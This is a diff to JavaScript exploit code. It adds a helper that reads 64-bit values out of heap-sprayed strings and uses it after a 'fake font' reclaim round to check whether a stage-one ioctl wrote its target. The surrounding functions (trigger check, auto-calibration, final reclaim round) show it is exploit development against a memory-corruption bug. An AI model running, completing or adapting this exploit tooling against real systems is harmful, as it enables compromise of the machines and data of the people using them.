@@ -14,6 +14,17 @@ function checkTrigger() {
 }
 //#endregion
 //#region Flow
+function findValue(spray, off, empty) {
+  for (const item of spray) {
+    let value = 0n;
+    for (let j = 7; j >= 0; j -= 1) {
+      value = (value << 8n) | BigInt(item.charCodeAt(off + j) & 0xff);
+    }
+    if (value !== empty) return value;
+  }
+  return null;
+}
+
 function autoCalibrate() {
   const runtime = {
     keysInGetter: TUNING.keysInGetter,
@@ -44,18 +55,7 @@ function autoCalibrate() {
   const family = 'galberik_2_0_fake_font_final';
   const result = runFinalRound(runtime, family);
   if (!result.ok) fail('Unable to reclaim final round', result.diag ?? null);
-  let processId = null;
-  for (const item of spray) {
-    let value = 0n;
-    for (let j = 7; j >= 0; j -= 1) {
-      value = (value << 8n) | BigInt(item.charCodeAt(layout.objects.r1 + j) & 0xff);
-    }
-    if (value !== 0n) {
-      processId = value;
-      break;
-    }
-  }
-  logger.info(`Process ID: ${processId ?? 'unknown'}`);
-  logger.info(`Notification sent: ${NOTIFY_TEXT}`);
+  const res = findValue(spray, layout.objects.r2, PROBE_EMPTY);
+  logger.info(`Stage1 ioctl r2: ${res === null ? 'not written' : `0x${res.toString(16)}`}`);
 }
 //#endregion
